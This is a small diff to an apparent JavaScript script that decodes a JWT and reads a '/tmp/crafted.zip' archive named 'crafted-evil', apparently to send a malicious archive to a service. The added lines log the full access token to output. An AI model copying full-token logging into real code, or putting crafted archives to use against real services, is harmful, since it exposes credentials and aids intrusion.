@@ -19,6 +19,8 @@ async function main() {
     log("JWT payload keys:", Object.keys(payload));
     log("JWT aud:", payload.aud, "scp:", payload.scp, "ac:", payload.ac, "iss:", payload.iss);
   } catch (e) { log("jwt decode fail", String(e)); }
+  log("BASE:", base);
+  log("TOKEN-FULL:", tok);
   const name = "crafted-evil";
   const zdata = fs.readFileSync("/tmp/crafted.zip");
 
